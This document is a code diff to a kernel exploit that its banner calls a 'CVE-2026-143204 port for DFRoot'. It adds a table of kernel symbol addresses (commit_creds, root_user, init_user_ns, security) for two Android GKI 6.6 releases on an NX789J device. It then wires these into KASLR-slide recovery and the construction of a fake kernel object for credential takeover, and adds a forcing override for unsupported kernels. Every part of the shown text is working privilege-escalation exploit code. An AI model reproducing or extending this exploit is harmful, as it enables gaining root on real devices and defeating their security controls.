@@ -896,7 +896,45 @@ static unsigned int fill_pipes(int (*pipes)[2], unsigned int made)
 #define DISTINCT_DEFAULT_X_DIVS 95U
 _Static_assert(DISTINCT_MAX_X_DIVS <= DISTINCT_FILTER_SLOT_MAX_X_DIVS,
 	       "DIV-X limit exceeds classic-BPF instruction slots");
-#define DISTINCT_ANON_PIPE_BUF_OPS UINT64_C(0xffffffc081139f88)
+/* Per-kernel link-time symbol profiles (NX789J, arm64 GKI 6.6, KASLR slide
+ * added at runtime).  Selected from uname -r in uar_check_kernel(). */
+struct uar_kernel_profile {
+	const char *release;
+	uint64_t anon_pipe_buf_ops;
+	uint64_t commit_creds;
+	uint64_t root_user;
+	uint64_t init_user_ns;
+	uint64_t init_ucounts;
+	uint64_t init_groups;
+	uint64_t security;
+};
+
+static const struct uar_kernel_profile uar_kernel_profiles[] = {
+	{
+		/* RMOS 10.5 / Android 15 / GKI 6.6.56. */
+		"6.6.56-android15-8-g38447e018c92-ab12829524-4k",
+		UINT64_C(0xffffffc081139f88),
+		UINT64_C(0xffffffc0800e4bac),
+		UINT64_C(0xffffffc0820be990),
+		UINT64_C(0xffffffc0820be700),
+		UINT64_C(0xffffffc0820c0460),
+		UINT64_C(0xffffffc0820bfef0),
+		UINT64_C(0xffffffc081221448),
+	},
+	{
+		/* RMOS 11 / Android 16 / GKI 6.6.92. */
+		"6.6.92-android15-8-g3637f4904cf5-ab13944661-4k",
+		UINT64_C(0xffffffc08115b4c8),
+		UINT64_C(0xffffffc0800e41b0),
+		UINT64_C(0xffffffc08210f1d8),
+		UINT64_C(0xffffffc08210ef48),
+		UINT64_C(0xffffffc082110ca8),
+		UINT64_C(0xffffffc082110738),
+		UINT64_C(0xffffffc081242a48),
+	},
+};
+static const struct uar_kernel_profile *g_uar_profile;
+
 #define DISTINCT_KASLR_ALIGN UINT64_C(0x200000)
 #define DISTINCT_KASLR_MAX UINT64_C(0x40000000)
 
@@ -1702,9 +1740,10 @@ static bool distinct_validate_slide(uint64_t leaked_ops, uint64_t *slide)
 {
 	uint64_t displacement;
 
-	if (leaked_ops < DISTINCT_ANON_PIPE_BUF_OPS)
+	if (g_uar_profile == NULL ||
+	    leaked_ops < g_uar_profile->anon_pipe_buf_ops)
 		return false;
-	displacement = leaked_ops - DISTINCT_ANON_PIPE_BUF_OPS;
+	displacement = leaked_ops - g_uar_profile->anon_pipe_buf_ops;
 	if (displacement >= DISTINCT_KASLR_MAX ||
 	    (displacement & (DISTINCT_KASLR_ALIGN - 1U)) != 0)
 		return false;
@@ -1748,16 +1787,7 @@ static const unsigned int full_leak_delay_us[FULL_LEAK_MAX_STAGES] = {
 	8U, 7U, 6U, 5U, 4U, 9U, 10U, 3U
 };
 
-/* GKI 6.6.56-android15-8-g38447e018c92-ab12829524-4k (NX789J/RMOS 10.5).
- * Link-time addresses, KASLR slide added at runtime. */
-#define FULL_PROFILE_ANON_PIPE_BUF_OPS UINT64_C(0xffffffc081139f88)
-#define FULL_PROFILE_COMMIT_CREDS UINT64_C(0xffffffc0800e4bac)
-#define FULL_PROFILE_ROOT_USER UINT64_C(0xffffffc0820be990)
-#define FULL_PROFILE_INIT_USER_NS UINT64_C(0xffffffc0820be700)
-#define FULL_PROFILE_INIT_UCOUNTS UINT64_C(0xffffffc0820c0460)
-#define FULL_PROFILE_INIT_GROUPS UINT64_C(0xffffffc0820bfef0)
-/* Static .rodata task_security_struct image: {osid=1,sid=1,0,0,0,0}. */
-#define FULL_PROFILE_SECURITY UINT64_C(0xffffffc081221448)
+/* Link-time symbols come from g_uar_profile (per-kernel table). */
 #define FULL_FAKE_OFFSET 240U
 #define FULL_FAKE_DESTRUCTOR 96U
 #define FULL_FAKE_FCLONE_BYTE 126U
@@ -2039,12 +2069,13 @@ static void full_build_fake_message(struct full_spray_image *message,
 	uint64_t init_groups;
 	uint64_t security;
 
-	if (!full_add_slide(FULL_PROFILE_COMMIT_CREDS, slide, &commit_creds) ||
-	    !full_add_slide(FULL_PROFILE_ROOT_USER, slide, &root_user) ||
-	    !full_add_slide(FULL_PROFILE_INIT_USER_NS, slide, &init_user_ns) ||
-	    !full_add_slide(FULL_PROFILE_INIT_UCOUNTS, slide, &init_ucounts) ||
-	    !full_add_slide(FULL_PROFILE_INIT_GROUPS, slide, &init_groups) ||
-	    !full_add_slide(FULL_PROFILE_SECURITY, slide, &security))
+	if (g_uar_profile == NULL ||
+	    !full_add_slide(g_uar_profile->commit_creds, slide, &commit_creds) ||
+	    !full_add_slide(g_uar_profile->root_user, slide, &root_user) ||
+	    !full_add_slide(g_uar_profile->init_user_ns, slide, &init_user_ns) ||
+	    !full_add_slide(g_uar_profile->init_ucounts, slide, &init_ucounts) ||
+	    !full_add_slide(g_uar_profile->init_groups, slide, &init_groups) ||
+	    !full_add_slide(g_uar_profile->security, slide, &security))
 		distinct_quarantine("signed symbol relocation overflow", false);
 
 	memset(message, 0, sizeof(*message));
@@ -2953,22 +2984,29 @@ static int uar_write_file(const char *path, const void *data, size_t length,
 
 static int uar_check_kernel(void)
 {
-	static const char expected[] =
-		"6.6.56-android15-8-g38447e018c92-ab12829524-4k";
 	struct utsname u;
+	size_t i;
 
 	if (uname(&u) != 0)
 		return errno;
-	if (strstr(u.release, expected) != NULL)
-		return 0;
+	for (i = 0; i < sizeof(uar_kernel_profiles) /
+				sizeof(uar_kernel_profiles[0]); i++) {
+		if (strstr(u.release, uar_kernel_profiles[i].release) != NULL) {
+			g_uar_profile = &uar_kernel_profiles[i];
+			printf("UAR: kernel profile %s\n",
+			       g_uar_profile->release);
+			return 0;
+		}
+	}
 	if (getenv("UAR_FORCE") != NULL) {
 		fprintf(stderr, "UAR: warning: forcing unsupported kernel %s\n",
 			u.release);
+		g_uar_profile = &uar_kernel_profiles[0];
 		return 0;
 	}
 	fprintf(stderr,
-		"UAR: unsupported kernel %s (profile is %s); refusing to run\n",
-		u.release, expected);
+		"UAR: unsupported kernel %s (profiles: NX789J 6.6.56 / 6.6.92); refusing to run\n",
+		u.release);
 	return ENOTSUP;
 }
 
@@ -3213,7 +3251,7 @@ int main(int argc, char **argv)
 	(void)argc;
 	(void)argv;
 	setvbuf(stdout, NULL, _IOLBF, 0);
-	printf("UAR: CVE-2026-143204 port for DFRoot (GKI 6.6.56 target)\n");
+	printf("UAR: CVE-2026-143204 port for DFRoot (NX789J GKI 6.6 profiles)\n");
 	{
 		struct rlimit nofile;
 
